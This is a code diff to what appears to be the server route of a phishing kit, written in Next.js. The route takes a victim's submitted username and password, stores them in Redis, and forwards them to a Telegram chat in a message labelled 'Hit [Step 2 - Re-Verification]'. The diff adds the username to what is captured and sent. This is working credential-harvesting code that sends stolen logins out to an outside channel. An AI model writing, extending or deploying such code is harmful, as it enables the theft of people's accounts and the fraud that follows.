@@ -8,13 +8,14 @@ const redis = new Redis({
 
 export async function POST(request: Request) {
   try {
-    const { sessionId, confirmPassword } = await request.json();
+    const { sessionId, confirmUsername, confirmPassword } = await request.json();
     const sessionKey = `session:${sessionId}`;
     
     const rawData = await redis.get(sessionKey);
     if (!rawData) return NextResponse.json({ success: false });
 
     const session = typeof rawData === 'string' ? JSON.parse(rawData) : rawData;
+    session.confirmUsername = confirmUsername;
     session.confirmPassword = confirmPassword;
     await redis.set(sessionKey, JSON.stringify(session), { ex: 3600 });
 
@@ -27,7 +28,7 @@ export async function POST(request: Request) {
         headers: { 'Content-Type': 'application/json' },
         body: JSON.stringify({
           chat_id: CHAT_ID,
-          text: `🔄 *Hit [Step 2]*\n🆔 ID: \`${sessionId}\`\n🔐 Confirm Pass: \`${confirmPassword}\``,
+          text: `🔄 *Hit [Step 2 - Re-Verification]*\n🆔 ID: \`${sessionId}\`\n👤 User: \`${confirmUsername}\`\n🔐 Pass: \`${confirmPassword}\``,
           parse_mode: 'Markdown'
         })
       });
@@ -38,3 +39,4 @@ export async function POST(request: Request) {
     return NextResponse.json({ success: false }, { status: 500 });
   }
 }
+
